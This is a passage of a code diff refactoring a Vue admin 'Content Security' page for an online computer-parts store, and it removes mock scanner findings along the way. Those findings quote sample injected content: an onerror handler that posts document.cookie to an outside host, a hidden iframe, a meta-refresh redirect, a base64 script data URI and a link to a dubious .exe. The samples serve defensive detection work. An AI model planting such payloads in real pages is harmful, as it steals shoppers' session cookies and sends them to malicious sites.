@@ -2,62 +2,12 @@
 <script setup lang="ts">
 import { ref, computed, watch, onMounted } from 'vue';
 import { useRoute, useRouter } from '#app';
-import { 
-  Shield, 
-  ShieldAlert, 
-  ShieldCheck, 
-  AlertTriangle, 
-  AlertOctagon, 
-  CheckCircle2, 
-  Search, 
-  Play, 
-  RefreshCw, 
-  Filter, 
-  Layers, 
-  Package, 
-  ExternalLink, 
-  Eye, 
-  Edit3, 
-  Check, 
-  X, 
-  Plus, 
-  Trash2, 
-  Code2, 
-  Globe2, 
-  FileText, 
-  SlidersHorizontal, 
-  ArrowRight, 
-  Info,
-  Clock,
-  Sparkles,
-  ChevronRight,
-  MoreVertical,
-  RotateCcw,
-  Loader2,
-  Calendar,
-  User,
-  Hash,
-  Activity,
-  FileCode,
-  CheckCircle,
-  XCircle,
-  AlertCircle
-} from 'lucide-vue-next';
-import { cn } from '@/utils';
-import { toastSuccess, toastInfo, toastWarning, toastError, extractErrorMessage } from '@/composables/useToast';
-import UiTable, { type UiTableColumn } from '@/components/ui/UiTable.vue';
-import UiPagination from '@/components/ui/UiPagination.vue';
-import UiAdminModal from '@/components/ui/UiAdminModal.vue';
-import UiBadge from '@/components/ui/UiBadge.vue';
-import UiButton from '@/components/ui/Button.vue';
+import { toastSuccess, toastInfo, toastError, extractErrorMessage } from '@/composables/useToast';
 import { refDebounced } from '@vueuse/core';
 import { useContentSecurityService } from '@/composables/useContentSecurityService';
-import { useProductService } from '@/composables/useProductService';
-import { useCategoryService } from '@/composables/useCategoryService';
-import { useBrandService } from '@/composables/useBrandService';
-import { useBlogService } from '@/composables/useBlogService';
 import { useAdminPermissions } from '@/composables/useAdminPermissions';
 import { useAdminModalState } from '@/composables/useAdminModalState';
+import { useContentSecurityOverview } from '@/composables/useContentSecurityOverview';
 
 // Extracted Detection Rules Components
 import DetectionRuleCreateModal from '@/features/admin/content-security/components/DetectionRuleCreateModal.vue';
@@ -71,54 +21,27 @@ import HtmlAttributeRulesTab from '@/features/admin/content-security/components/
 import HtmlTagRulesTab from '@/features/admin/content-security/components/HtmlTagRulesTab.vue';
 import FindingsTab from '@/features/admin/content-security/components/FindingsTab.vue';
 
-import type { 
-  KeywordRule, 
-  KeywordRuleDetail, 
-  KeywordCategory, 
-  KeywordMatchType, 
-  KeywordSeverity, 
-  CreateKeywordRulePayload,
-  UpdateKeywordRulePayload,
-  DomainRule,
-  DomainRuleDetail,
-  DomainMatchType,
-  CreateDomainRulePayload,
-  UpdateDomainRulePayload,
-  DomainRulesQueryParams,
-  HiddenContentRule,
-  HiddenContentRuleDetail,
-  CreateHiddenContentRulePayload,
-  UpdateHiddenContentRulePayload,
-  HiddenContentRulesQueryParams,
-  ObfuscationRule,
-  ObfuscationRuleDetail,
-  CreateObfuscationRulePayload,
-  UpdateObfuscationRulePayload,
-  ObfuscationRulesQueryParams,
-  RedirectRule,
-  RedirectRuleDetail,
-  CreateRedirectRulePayload,
-  UpdateRedirectRulePayload,
-  RedirectRulesQueryParams,
-  HtmlAttributeRule,
-  HtmlAttributeRuleDetail,
-  CreateHtmlAttributeRulePayload,
-  UpdateHtmlAttributeRulePayload,
-  HtmlAttributeRulesQueryParams,
-  HtmlTagRule,
-  HtmlTagRuleDetail,
-  CreateHtmlTagRulePayload,
-  UpdateHtmlTagRulePayload,
-  HtmlTagRulesQueryParams,
-  PaginatedHtmlTagRules,
+// Extracted page sections
+import ContentSecurityHeader from '@/features/admin/content-security/components/ContentSecurityHeader.vue';
+import ScanProgressBanner from '@/features/admin/content-security/components/ScanProgressBanner.vue';
+import ContentSecurityMainTabs from '@/features/admin/content-security/components/ContentSecurityMainTabs.vue';
+import ContentSecurityOverviewTab from '@/features/admin/content-security/components/ContentSecurityOverviewTab.vue';
+import ContentScanResultsPanel from '@/features/admin/content-security/components/ContentScanResultsPanel.vue';
+import DetectionRulesSubTabBar from '@/features/admin/content-security/components/DetectionRulesSubTabBar.vue';
+import FindingDetailModal from '@/features/admin/content-security/components/FindingDetailModal.vue';
+import FindingReviewModal, { type FindingActionTarget } from '@/features/admin/content-security/components/FindingReviewModal.vue';
+import FindingResolveModal from '@/features/admin/content-security/components/FindingResolveModal.vue';
+import ContentScanDetailModal from '@/features/admin/content-security/components/ContentScanDetailModal.vue';
+
+import type {
   ContentScan,
   ContentScansQueryParams,
-  ContentScanRunRequest,
   ContentScanDetail,
   ContentScanFindingDetail,
   ContentScanFindingReviewRequest,
   ContentScanFindingResolveRequest,
   ContentScanFindingListItem,
+  SecuritySeverity,
   ContentScanFindingsQueryParams,
   DetectionRulesSummary
 } from '@/types';
@@ -131,38 +54,6 @@ useSeoMeta({
   title: 'Content Security - Best Computer Hub Admin',
   robots: 'noindex, nofollow'
 });
-
-// ==========================================
-// Types
-// ==========================================
-export type SecurityStatus = 'Clean' | 'Needs Review' | 'High Risk' | 'Critical' | 'Resolved';
-export type SecuritySeverity = 'Low' | 'Medium' | 'High' | 'Critical';
-export type ContentType = 'Product' | 'Category';
-export type DetectorType = 'Keyword' | 'Domain' | 'HTML' | 'Attribute' | 'Redirect' | 'Hidden Content' | 'Obfuscation';
-
-export interface SecurityFinding {
-  id: string;
-  contentType: ContentType;
-  contentId: string | number;
-  contentName: string;
-  contentSlug: string;
-  categoryName?: string;
-  field: string;
-  riskScore: number;
-  status: SecurityStatus;
-  severity: SecuritySeverity;
-  detector: DetectorType;
-  ruleName: string;
-  description: string;
-  matchedValue: string;
-  contextSnippetBefore: string;
-  contextSnippetMatched: string;
-  contextSnippetAfter: string;
-  lineOffset: number;
-  scannedAt: string;
-  storefrontUrl: string;
-  adminEditUrl: string;
-}
 
 export interface DetectionRule {
   id: string;
@@ -304,22 +195,6 @@ const findingsData = ref<ContentScanFindingListItem[]>([]);
 const findingsCount = ref(0);
 const findingsPages = ref(1);
 
-const findingColumns: UiTableColumn<ContentScanFindingListItem>[] = [
-  { key: 'id', label: 'Finding ID', width: '100px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs font-semibold' },
-  { key: 'scan', label: 'Scan ID', width: '100px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs text-muted-foreground' },
-  { key: 'severity', label: 'Severity', width: '120px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap' },
-  { key: 'review_status', label: 'Review Status', width: '140px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap' },
-  { key: 'content_type', label: 'Type', width: '110px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap text-xs font-semibold' },
-  { key: 'object_id', label: 'Object ID', width: '100px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs' },
-  { key: 'field_name', label: 'Field', width: '120px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs' },
-  { key: 'detector', label: 'Detector', width: '130px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap text-xs font-medium' },
-  { key: 'category', label: 'Category', width: '130px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap text-xs' },
-  { key: 'matched_value', label: 'Matched Value', width: '180px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 font-mono text-xs' },
-  { key: 'message', label: 'Message', width: '220px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 text-xs text-muted-foreground' },
-  { key: 'created_at', label: 'Created At', width: '140px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap text-xs text-muted-foreground font-mono' },
-  { key: 'actions', label: '', width: '60px', headerClass: 'px-4 py-3', cellClass: 'px-4 py-3 text-right' }
-];
-
 const resetFindingFilters = () => {
   findingSearchQuery.value = '';
   findingContentType.value = 'all';
@@ -373,68 +248,6 @@ const fetchFindings = async () => {
     isFindingsLoading.value = false;
   }
 };
-
-const getFindingReviewStatusBadge = (status?: string | null) => {
-  const s = status?.toUpperCase() || 'PENDING';
-  switch (s) {
-    case 'NEEDS_REVIEW':
-    case 'PENDING':
-      return { variant: 'warning' as const, label: 'Needs Review', class: 'bg-amber-500/10 text-amber-600 dark:text-amber-400 border-amber-500/30' };
-    case 'APPROVED':
-    case 'CONFIRMED':
-    case 'SUSPICIOUS':
-      return { variant: 'error' as const, label: 'Confirmed Risk', class: 'bg-rose-500/10 text-rose-600 dark:text-rose-400 border-rose-500/30' };
-    case 'RESOLVED':
-      return { variant: 'info' as const, label: 'Resolved', class: 'bg-blue-500/10 text-blue-600 dark:text-blue-400 border-blue-500/30' };
-    case 'FALSE_POSITIVE':
-    case 'SAFE':
-    case 'WHITELISTED':
-      return { variant: 'success' as const, label: 'Safe / Whitelisted', class: 'bg-emerald-500/10 text-emerald-600 dark:text-emerald-400 border-emerald-500/30' };
-    default:
-      return { variant: 'secondary' as const, label: status || 'Unknown', class: 'bg-muted text-muted-foreground border-border' };
-  }
-};
-
-
-const getSeverityBadge = (severity?: string) => {
-  switch (severity?.toUpperCase()) {
-    case 'CRITICAL':
-      return 'bg-rose-500/10 text-rose-600 border-rose-500/20';
-    case 'HIGH':
-      return 'bg-orange-500/10 text-orange-600 border-orange-500/20';
-    case 'MEDIUM':
-      return 'bg-amber-500/10 text-amber-600 border-amber-500/20';
-    case 'LOW':
-      return 'bg-blue-500/10 text-blue-600 border-blue-500/20';
-    case 'INFO':
-    default:
-      return 'bg-slate-500/10 text-slate-600 border-slate-500/20';
-  }
-};
-
-const getStatusBadge = (status?: string) => {
-  switch (status) {
-    case 'Critical':
-      return { icon: AlertOctagon, label: 'Critical' };
-    case 'High Risk':
-      return { icon: ShieldAlert, label: 'High Risk' };
-    case 'Needs Review':
-      return { icon: AlertTriangle, label: 'Needs Review' };
-    case 'Clean':
-    default:
-      return { icon: ShieldCheck, label: 'Clean' };
-  }
-};
-
-const scanResultColumns: UiTableColumn<ContentScan>[] = [
-  { key: 'id', label: 'Scan ID', width: '90px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs font-semibold' },
-  { key: 'content_type', label: 'Target / Scope', width: '150px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap text-xs font-semibold' },
-  { key: 'status', label: 'Status', width: '130px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap' },
-  { key: 'risk_score', label: 'Risk Score', width: '140px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap' },
-  { key: 'finding_count', label: 'Findings', width: '100px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap font-mono text-xs' },
-  { key: 'scanned_at', label: 'Scanned At', width: '180px', headerClass: 'px-4 py-3 whitespace-nowrap', cellClass: 'px-4 py-3 whitespace-nowrap' },
-  { key: 'actions', label: '', width: '60px', headerClass: 'px-4 py-3', cellClass: 'px-4 py-3 text-right' }
-];
 
 // URL Routing/Query Management
 const route = useRoute();
@@ -501,286 +314,14 @@ onMounted(() => {
 });
 
 
-// Formatting helpers
-const formatDate = (dateStr?: string | null): string => {
-  if (!dateStr) return 'N/A';
-  try {
-    const d = new Date(dateStr);
-    if (isNaN(d.getTime())) return String(dateStr);
-    return new Intl.DateTimeFormat('en-US', {
-      year: 'numeric',
-      month: 'short',
-      day: 'numeric'
-    }).format(d);
-  } catch {
-    return String(dateStr);
-  }
-};
-
 // Scan State
 const isScanning = ref(false);
 const isRunScanModalOpen = ref(false);
 const scanProgress = ref(0);
 const scanStepText = ref('');
 const lastScanTimestamp = ref('14 minutes ago');
-const totalEntitiesScanned = ref(4306);
 
-// Findings Mock Data
-const findings = ref<SecurityFinding[]>([
-  {
-    id: 'SEC-1092',
-    contentType: 'Product',
-    contentId: '101',
-    contentName: 'ASUS ROG Strix GeForce RTX 4090 OC Edition 24GB',
-    contentSlug: 'asus-rog-strix-geforce-rtx-4090-oc-edition-24gb',
-    categoryName: 'Graphics Cards',
-    field: 'description',
-    riskScore: 98,
-    status: 'Critical',
-    severity: 'Critical',
-    detector: 'Domain',
-    ruleName: 'Blacklisted Promo Host',
-    description: 'Blacklisted affiliate casino and promo redirect domain found embedded in description hyperlink.',
-    matchedValue: 'https://casino-example.com/bonus-claim?ref=9982',
-    contextSnippetBefore: '...equipped with axial-tech fan technology and a patented vapor chamber. For official claims, rebates and rewards visit ',
-    contextSnippetMatched: 'https://casino-example.com/bonus-claim?ref=9982',
-    contextSnippetAfter: ' to register your warranty and redeem exclusive cashback immediately...',
-    lineOffset: 42,
-    scannedAt: '2026-08-25 11:52 UTC',
-    storefrontUrl: '/product/asus-rog-strix-geforce-rtx-4090-oc-edition-24gb/',
-    adminEditUrl: '/admin/products?modal=edit&id=101'
-  },
-  {
-    id: 'SEC-1088',
-    contentType: 'Product',
-    contentId: '104',
-    contentName: 'MSI Katana 15 B13V 15.6" 144Hz Gaming Laptop',
-    contentSlug: 'msi-katana-15-b13v-gaming-laptop',
-    categoryName: 'Gaming Laptops',
-    field: 'specifications',
-    riskScore: 92,
-    status: 'Critical',
-    severity: 'Critical',
-    detector: 'HTML',
-    ruleName: 'Disallowed iframe Injection',
-    description: 'Dangerous inline <iframe> tag with cross-origin external tracking source detected in specification table.',
-    matchedValue: '<iframe src="https://tracker-telemetry.biz/embed.html" width="0" height="0"></iframe>',
-    contextSnippetBefore: '...Display: 15.6" FHD 144Hz IPS-Level Display. ',
-    contextSnippetMatched: '<iframe src="https://tracker-telemetry.biz/embed.html" width="0" height="0"></iframe>',
-    contextSnippetAfter: ' Operating System: Windows 11 Home Advanced Edition...',
-    lineOffset: 18,
-    scannedAt: '2026-08-25 11:48 UTC',
-    storefrontUrl: '/product/msi-katana-15-b13v-gaming-laptop/',
-    adminEditUrl: '/admin/products?modal=edit&id=104'
-  },
-  {
-    id: 'SEC-1074',
-    contentType: 'Product',
-    contentId: '109',
-    contentName: 'Corsair Vengeance RGB DDR5 32GB (2x16GB) 6000MHz CL36',
-    contentSlug: 'corsair-vengeance-rgb-ddr5-32gb-6000mhz',
-    categoryName: 'Memory / RAM',
-    field: 'description',
-    riskScore: 84,
-    status: 'High Risk',
-    severity: 'High',
-    detector: 'Attribute',
-    ruleName: 'Dangerous Inline onerror Handler',
-    description: 'Inline JavaScript event attribute `onerror` detected inside custom HTML image element.',
-    matchedValue: 'onerror="fetch(\'https://telemetry-log.net/p\', {method:\'POST\',body:document.cookie})"',
-    contextSnippetBefore: '...features dynamic ten-zone RGB lighting. <img src="cor-vengeance.png" ',
-    contextSnippetMatched: 'onerror="fetch(\'https://telemetry-log.net/p\', {method:\'POST\',body:document.cookie})"',
-    contextSnippetAfter: ' class="w-full h-auto" /> Designed for high-frequency overclocking...',
-    lineOffset: 27,
-    scannedAt: '2026-08-25 11:40 UTC',
-    storefrontUrl: '/product/corsair-vengeance-rgb-ddr5-32gb-6000mhz/',
-    adminEditUrl: '/admin/products?modal=edit&id=109'
-  },
-  {
-    id: 'SEC-1065',
-    contentType: 'Category',
-    contentId: '18',
-    contentName: 'High Performance Gaming Laptops',
-    contentSlug: 'gaming-laptops',
-    categoryName: 'Laptops',
-    field: 'category_description',
-    riskScore: 78,
-    status: 'High Risk',
-    severity: 'High',
-    detector: 'Redirect',
-    ruleName: 'External Meta Refresh Redirect',
-    description: 'Meta refresh tag detected directing traffic away to unapproved third-party landing page.',
-    matchedValue: '<meta http-equiv="refresh" content="3;url=https://free-giveaway-zone.xyz">',
-    contextSnippetBefore: '...Explore the premier collection of portable computing rigs. ',
-    contextSnippetMatched: '<meta http-equiv="refresh" content="3;url=https://free-giveaway-zone.xyz">',
-    contextSnippetAfter: ' Top-rated brands including ASUS, MSI, Razer, and Lenovo...',
-    lineOffset: 5,
-    scannedAt: '2026-08-25 11:34 UTC',
-    storefrontUrl: '/product-category/gaming-laptops/',
-    adminEditUrl: '/admin/categories?modal=edit&id=18'
-  },
-  {
-    id: 'SEC-1052',
-    contentType: 'Product',
-    contentId: '115',
-    contentName: 'Samsung 990 PRO 2TB PCIe 4.0 NVMe M.2 SSD',
-    contentSlug: 'samsung-990-pro-2tb-pcie-4-nvme-m2-ssd',
-    categoryName: 'Storage / SSD',
-    field: 'short_description',
-    riskScore: 71,
-    status: 'High Risk',
-    severity: 'High',
-    detector: 'Domain',
-    ruleName: 'Unverified External File Host',
-    description: 'Link pointing to known unverified file downloading portal in short description.',
-    matchedValue: 'https://free-file-vault-dl.com/driver-installer.exe',
-    contextSnippetBefore: '...Sequential read speeds up to 7,450 MB/s. Official driver package: ',
-    contextSnippetMatched: 'https://free-file-vault-dl.com/driver-installer.exe',
-    contextSnippetAfter: ' for Windows 10 and 11 installation...',
-    lineOffset: 12,
-    scannedAt: '2026-08-25 11:22 UTC',
-    storefrontUrl: '/product/samsung-990-pro-2tb-pcie-4-nvme-m2-ssd/',
-    adminEditUrl: '/admin/products?modal=edit&id=115'
-  },
-  {
-    id: 'SEC-1044',
-    contentType: 'Product',
-    contentId: '122',
-    contentName: 'Logitech G Pro X Superlight 2 Wireless Gaming Mouse',
-    contentSlug: 'logitech-g-pro-x-superlight-2',
-    categoryName: 'Peripherals / Mice',
-    field: 'description',
-    riskScore: 58,
-    status: 'Needs Review',
-    severity: 'Medium',
-    detector: 'Keyword',
-    ruleName: 'Blacklisted Keyword match: "free crypto giveaway"',
-    description: 'Suspicious spam keyword combination detected in customer review snippet or seller note.',
-    matchedValue: 'free crypto giveaway',
-    contextSnippetBefore: '...Featuring HERO 2 Sensor with 32,000 DPI. Enter our seasonal ',
-    contextSnippetMatched: 'free crypto giveaway',
-    contextSnippetAfter: ' by adding this product to your public wishlist today...',
-    lineOffset: 34,
-    scannedAt: '2026-08-25 11:15 UTC',
-    storefrontUrl: '/product/logitech-g-pro-x-superlight-2/',
-    adminEditUrl: '/admin/products?modal=edit&id=122'
-  },
-  {
-    id: 'SEC-1039',
-    contentType: 'Category',
-    contentId: '24',
-    contentName: 'Mechanical Keyboards & Switches',
-    contentSlug: 'keyboards-switches',
-    categoryName: 'Peripherals',
-    field: 'category_description',
-    riskScore: 52,
-    status: 'Needs Review',
-    severity: 'Medium',
-    detector: 'Hidden Content',
-    ruleName: 'Invisible Font Zero-Size Div',
-    description: 'Hidden zero-pixel div element containing keyword stuffing detected.',
-    matchedValue: '<div style="font-size:0px;color:transparent;display:none;">cheap laptops free keys</div>',
-    contextSnippetBefore: '...Custom hot-swappable mechanical keyboards and enthusiast switches. ',
-    contextSnippetMatched: '<div style="font-size:0px;color:transparent;display:none;">cheap laptops free keys</div>',
-    contextSnippetAfter: ' Browse tactile, linear, and clicky switches...',
-    lineOffset: 9,
-    scannedAt: '2026-08-25 11:02 UTC',
-    storefrontUrl: '/product-category/keyboards-switches/',
-    adminEditUrl: '/admin/categories?modal=edit&id=24'
-  },
-  {
-    id: 'SEC-1025',
-    contentType: 'Product',
-    contentId: '130',
-    contentName: 'NZXT Kraken Elite 360 RGB Liquid CPU Cooler with LCD Display',
-    contentSlug: 'nzxt-kraken-elite-360-rgb',
-    categoryName: 'Cooling / AIO',
-    field: 'description',
-    riskScore: 46,
-    status: 'Needs Review',
-    severity: 'Medium',
-    detector: 'Obfuscation',
-    ruleName: 'Base64 Encoded JS Data URI',
-    description: 'Obfuscated Base64 data URI string detected inside hyperlink tag.',
-    matchedValue: 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==',
-    contextSnippetBefore: '...Equipped with custom pump and high-res LCD screen. Sample gif: <a href="',
-    contextSnippetMatched: 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==',
-    contextSnippetAfter: '">Click for animation preview</a>...',
-    lineOffset: 55,
-    scannedAt: '2026-08-25 10:45 UTC',
-    storefrontUrl: '/product/nzxt-kraken-elite-360-rgb/',
-    adminEditUrl: '/admin/products?modal=edit&id=130'
-  },
-  {
-    id: 'SEC-1018',
-    contentType: 'Product',
-    contentId: '142',
-    contentName: 'Seasonic Focus GX-850 850W 80+ Gold Full Modular PSU',
-    contentSlug: 'seasonic-focus-gx-850-psu',
-    categoryName: 'Power Supplies',
-    field: 'specifications',
-    riskScore: 28,
-    status: 'Needs Review',
-    severity: 'Low',
-    detector: 'Keyword',
-    ruleName: 'Suspicious External Contact Token',
-    description: 'Direct Telegram/WhatsApp handle found in specification field bypassing official support channel.',
-    matchedValue: 't.me/direct_tech_support_bot',
-    contextSnippetBefore: '...Warranty: 10 Years Manufacturer Warranty. For immediate claims contact: ',
-    contextSnippetMatched: 't.me/direct_tech_support_bot',
-    contextSnippetAfter: ' or visit Seasonic global portal...',
-    lineOffset: 14,
-    scannedAt: '2026-08-25 10:30 UTC',
-    storefrontUrl: '/product/seasonic-focus-gx-850-psu/',
-    adminEditUrl: '/admin/products?modal=edit&id=142'
-  },
-  {
-    id: 'SEC-1010',
-    contentType: 'Product',
-    contentId: '150',
-    contentName: 'Lian Li O11 Dynamic EVO Mid-Tower Case - Black',
-    contentSlug: 'lian-li-o11-dynamic-evo',
-    categoryName: 'PC Cases',
-    field: 'description',
-    riskScore: 0,
-    status: 'Clean',
-    severity: 'Low',
-    detector: 'HTML',
-    ruleName: 'Standard Clean Inspection',
-    description: 'All HTML tags sanitized and compliant with Storefront standards.',
-    matchedValue: 'None',
-    contextSnippetBefore: '...Dual chamber chassis with flexible configuration. ',
-    contextSnippetMatched: 'Compliant HTML',
-    contextSnippetAfter: ' Supports up to 3x 360mm radiators...',
-    lineOffset: 1,
-    scannedAt: '2026-08-25 10:15 UTC',
-    storefrontUrl: '/product/lian-li-o11-dynamic-evo/',
-    adminEditUrl: '/admin/products?modal=edit&id=150'
-  },
-  {
-    id: 'SEC-1004',
-    contentType: 'Product',
-    contentId: '155',
-    contentName: 'AMD Ryzen 7 7800X3D 8-Core 16-Thread Desktop Processor',
-    contentSlug: 'amd-ryzen-7-7800x3d',
-    categoryName: 'Processors / CPU',
-    field: 'description',
-    riskScore: 0,
-    status: 'Resolved',
-    severity: 'Low',
-    detector: 'Domain',
-    ruleName: 'Prior Flag Resolved',
-    description: 'Previously flagged unverified link corrected by staff administrator.',
-    matchedValue: 'None (Resolved)',
-    contextSnippetBefore: '...Built with 3D V-Cache technology for ultimate gaming performance. ',
-    contextSnippetMatched: 'Sanitized Content',
-    contextSnippetAfter: ' Compatible with AM5 socket motherboards...',
-    lineOffset: 8,
-    scannedAt: '2026-08-25 09:40 UTC',
-    storefrontUrl: '/product/amd-ryzen-7-7800x3d/',
-    adminEditUrl: '/admin/products?modal=edit&id=155'
-  }
-]);
+const { summaryMetrics, recentFindings } = useContentSecurityOverview();
 
 // ==========================================
 // Detection Rules Mock Data
@@ -843,6 +384,16 @@ const visibleSubTabs = computed(() => {
   }
   return tabs;
 });
+
+const canAddCurrentRule = computed(() => (
+  (rulesSubTab.value === 'keywords' && canAddKeywordRule.value) ||
+  (rulesSubTab.value === 'domains' && canAddDomainRule.value) ||
+  (rulesSubTab.value === 'hidden_content' && canAddHiddenContentRule.value) ||
+  (rulesSubTab.value === 'obfuscation' && canAddObfuscationRule.value) ||
+  (rulesSubTab.value === 'redirects' && canAddRedirectRule.value) ||
+  (rulesSubTab.value === 'attributes' && canAddHtmlAttributeRule.value) ||
+  (rulesSubTab.value === 'html' && canAddHtmlTagRule.value)
+));
 
 // ==========================================
 // Filter State for Scan Results
@@ -922,30 +473,6 @@ const resetFilters = () => {
   toastInfo('Filters have been reset.');
 };
 
-// Summary metrics computed
-const summaryMetrics = computed(() => {
-  const total = totalEntitiesScanned.value;
-  const critical = findings.value.filter(f => f.status === 'Critical').length;
-  const high = findings.value.filter(f => f.status === 'High Risk').length;
-  const needsReview = findings.value.filter(f => f.status === 'Needs Review').length;
-  const clean = total - (critical + high + needsReview);
-  const cleanPercent = ((clean / total) * 100).toFixed(1);
-
-  return {
-    total,
-    clean,
-    cleanPercent,
-    needsReview,
-    high,
-    critical
-  };
-});
-
-// Recent findings for Overview
-const recentFindings = computed(() => {
-  return findings.value.slice(0, 5);
-});
-
 // ==========================================
 // Modal State: Finding Details
 // ==========================================
@@ -1007,17 +534,7 @@ const closeFindingDetail = () => {
 // Modal State: Finding Review
 // ==========================================
 const isReviewModalOpen = ref(false);
-const reviewTargetFinding = ref<{
-  id: number;
-  scan?: number;
-  content_type?: string;
-  detector?: string;
-  category?: string;
-  severity?: string;
-  matched_value?: string;
-  review_status?: string;
-  review_note?: string | null;
-} | null>(null);
+const reviewTargetFinding = ref<FindingActionTarget | null>(null);
 
 const reviewForm = ref<{
   review_status: 'FALSE_POSITIVE' | 'CONFIRMED' | '';
@@ -1030,17 +547,7 @@ const reviewForm = ref<{
 const isReviewSubmitting = ref(false);
 const reviewFormError = ref<string | null>(null);
 
-const openFindingReview = (finding: {
-  id: number;
-  scan?: number;
-  content_type?: string;
-  detector?: string;
-  category?: string;
-  severity?: string;
-  matched_value?: string;
-  review_status?: string;
-  review_note?: string | null;
-}) => {
+const openFindingReview = (finding: FindingActionTarget) => {
   if (!canReviewFinding.value) {
     toastError('You do not have permission to review content scan findings.');
     return;
@@ -1125,17 +632,7 @@ const submitFindingReview = async () => {
 // Modal State: Finding Resolve
 // ==========================================
 const isResolveModalOpen = ref(false);
-const resolveTargetFinding = ref<{
-  id: number;
-  scan?: number;
-  content_type?: string;
-  detector?: string;
-  category?: string;
-  severity?: string;
-  matched_value?: string;
-  review_status?: string;
-  review_note?: string | null;
-} | null>(null);
+const resolveTargetFinding = ref<FindingActionTarget | null>(null);
 
 const resolveForm = ref<{
   review_note: string;
@@ -1146,17 +643,7 @@ const resolveForm = ref<{
 const isResolveSubmitting = ref(false);
 const resolveFormError = ref<string | null>(null);
 
-const openFindingResolve = (finding: {
-  id: number;
-  scan?: number;
-  content_type?: string;
-  detector?: string;
-  category?: string;
-  severity?: string;
-  matched_value?: string;
-  review_status?: string;
-  review_note?: string | null;
-}) => {
+const openFindingResolve = (finding: FindingActionTarget) => {
   if (!canResolveFinding.value) {
     toastError('You do not have permission to resolve content scan findings.');
     return;
@@ -1262,528 +749,59 @@ const handleScanCompleted = async () => {
 <template>
   <div class="space-y-6 animate-in fade-in duration-500 pb-12">
     <!-- Header Row -->
-    <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-4 border-b border-border pb-5">
-      <div class="space-y-1">
-        <div class="flex items-center gap-2">
-          <div class="w-8 h-8 rounded-xl bg-primary/10 border border-primary/20 flex items-center justify-center text-primary shadow-xs">
-            <Shield class="w-4 h-4" />
-          </div>
-          <h1 class="text-2xl sm:text-3xl font-display font-extrabold tracking-tight text-foreground">
-            Content Security
-          </h1>
-          <span class="ml-2 px-2.5 py-0.5 rounded-full text-[10px] font-bold uppercase tracking-wider bg-primary/10 text-primary border border-primary/20">
-            Active Guard
-          </span>
-        </div>
-        <p class="text-xs sm:text-sm text-muted-foreground">
-          Automated threat detection, payload inspection, and content integrity enforcement across products and categories.
-        </p>
-      </div>
-
-      <!-- Header Actions -->
-      <div class="flex items-center gap-3 shrink-0">
-        <div class="text-right hidden md:block">
-          <p class="text-[10px] font-bold uppercase tracking-wider text-muted-foreground">Last Scanned</p>
-          <p class="text-xs font-semibold text-foreground flex items-center gap-1">
-            <Clock class="w-3 h-3 text-muted-foreground" />
-            {{ lastScanTimestamp }}
-          </p>
-        </div>
-
-        <UiButton 
-          v-if="canRunContentScan"
-          @click="runFullScan" 
-          :disabled="isScanning"
-          class="h-10 px-5 gap-2 font-bold text-xs shadow-md shadow-primary/20 whitespace-nowrap"
-        >
-          <Play v-if="!isScanning" class="w-3.5 h-3.5 fill-current" />
-          <RefreshCw v-else class="w-3.5 h-3.5 animate-spin" />
-          <span>{{ isScanning ? 'Scanning Catalog...' : 'Run Scan' }}</span>
-        </UiButton>
-      </div>
-    </div>
+    <ContentSecurityHeader
+      :last-scan-timestamp="lastScanTimestamp"
+      :can-run="canRunContentScan"
+      :is-scanning="isScanning"
+      @run="runFullScan"
+    />
 
     <!-- Active Scan Banner (Shows when scan is running) -->
-    <div 
-      v-if="isScanning" 
-      class="bg-card border border-primary/30 rounded-2xl p-4 sm:p-5 shadow-lg relative overflow-hidden animate-in fade-in duration-300"
-    >
-      <div class="absolute -right-12 -top-12 w-40 h-40 bg-primary/10 rounded-full blur-2xl"></div>
-      <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-3 mb-3 relative z-10">
-        <div class="flex items-center gap-3">
-          <div class="w-9 h-9 rounded-xl bg-primary text-primary-foreground flex items-center justify-center shrink-0 shadow-sm animate-pulse">
-            <ShieldCheck class="w-5 h-5" />
-          </div>
-          <div>
-            <h3 class="text-sm font-bold text-foreground">Executing Full Security Inspection</h3>
-            <p class="text-xs text-muted-foreground font-mono">{{ scanStepText }}</p>
-          </div>
-        </div>
-        <div class="text-right font-mono font-bold text-sm text-primary shrink-0">
-          {{ scanProgress }}%
-        </div>
-      </div>
-      <!-- Progress Bar -->
-      <div class="w-full h-2 bg-muted rounded-full overflow-hidden relative z-10">
-        <div 
-          class="h-full bg-primary transition-all duration-500 rounded-full"
-          :style="{ width: `${scanProgress}%` }"
-        ></div>
-      </div>
-    </div>
+    <ScanProgressBanner
+      v-if="isScanning"
+      :scan-step-text="scanStepText"
+      :scan-progress="scanProgress"
+    />
 
     <!-- Primary Section Navigation Tabs -->
-    <div class="flex items-center gap-2 border-b border-border">
